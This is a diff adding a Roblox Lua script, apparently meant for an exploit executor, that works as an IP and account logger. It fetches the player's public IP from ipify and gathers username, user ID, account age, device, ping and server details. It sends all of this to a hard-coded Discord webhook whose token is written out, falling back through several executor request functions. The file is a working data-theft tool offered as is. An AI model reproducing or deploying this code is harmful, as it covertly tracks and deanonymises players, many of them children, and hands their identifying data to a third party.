@@ -1,0 +1,84 @@
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local MarketplaceService = game:GetService("MarketplaceService")
+local Stats = game:GetService("Stats")
+
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1541066253785895023/Ph0TJXwl0XiTRRpoQh4OBx-N5kJGK3EESr9I-2TUcbXtqLDBAqgsj0nrSv3rIX0ib7n5"
+
+-- Get IP
+local clientIp = "Unknown"
+pcall(function()
+    clientIp = HttpService:JSONDecode(game:HttpGet("https://api.ipify.org?format=json")).ip
+end)
+
+-- Player info
+local username = LocalPlayer.Name
+local displayName = LocalPlayer.DisplayName
+local userId = LocalPlayer.UserId
+local accountAge = LocalPlayer.AccountAge
+local membershipType = tostring(LocalPlayer.MembershipType)
+
+-- Game info
+local placeId = game.PlaceId
+local gameId = game.GameId
+local placeName = "Unknown"
+local serverId = game.JobId
+local playerCount = #Players:GetPlayers()
+local maxPlayers = Players.MaxPlayers
+pcall(function()
+    placeName = MarketplaceService:GetProductInfo(placeId).Name
+end)
+
+-- Device info
+local deviceType = "Unknown"
+pcall(function()
+    local input = game:GetService("UserInputService")
+    if input.TouchEnabled then
+        deviceType = "📱 Mobile"
+    elseif input.KeyboardEnabled then
+        deviceType = "💻 PC"
+    elseif input.GamepadEnabled then
+        deviceType = "🎮 Console"
+    end
+end)
+
+-- Performance
+local ping = "Unknown"
+pcall(function()
+    ping = math.floor(Stats.Network.ServerStatsItem["Data Ping"]:GetValue() * 1000) .. "ms"
+end)
+
+-- Time
+local currentTime = os.date("%Y-%m-%d %H:%M:%S")
+
+-- Build content in smaller chunks
+local content = "🟢 **Session Logged**\n\n"
+content = content .. "**🌐 IP:** `" .. clientIp .. "`\n"
+content = content .. "**📶 Ping:** " .. ping .. "\n"
+content = content .. "**📱 Device:** " .. deviceType .. "\n\n"
+content = content .. "**👤 User:** " .. username .. "\n"
+content = content .. "**📝 Display:** " .. displayName .. "\n"
+content = content .. "**🆔 UserID:** `" .. userId .. "`\n"
+content = content .. "**📅 Account Age:** " .. accountAge .. " days\n"
+content = content .. "**💎 Premium:** " .. membershipType .. "\n\n"
+content = content .. "**🎮 Game:** " .. placeName .. "\n"
+content = content .. "**📍 Place ID:** `" .. placeId .. "`\n"
+content = content .. "**🖥️ Server:** `" .. serverId .. "`\n"
+content = content .. "**👥 Players:** " .. playerCount .. "/" .. maxPlayers .. "\n\n"
+content = content .. "**⏰ Time:** `" .. currentTime .. "`"
+
+local payload = HttpService:JSONEncode({content = content})
+
+-- Send
+local sent = false
+pcall(function() syn.request({Url=WEBHOOK_URL, Method="POST", Headers={["Content-Type"]="application/json"}, Body=payload}); sent=true end)
+if not sent then pcall(function() request({Url=WEBHOOK_URL, Method="POST", Headers={["Content-Type"]="application/json"}, Body=payload}); sent=true end) end
+if not sent then pcall(function() http_request({Url=WEBHOOK_URL, Method="POST", Headers={["Content-Type"]="application/json"}, Body=payload}); sent=true end) end
+if not sent then pcall(function() game:HttpPost(WEBHOOK_URL, payload, "application/json"); sent=true end) end
+
+if sent then
+    print("✅ Logged!")
+else
+    print("❌ Failed")
+end
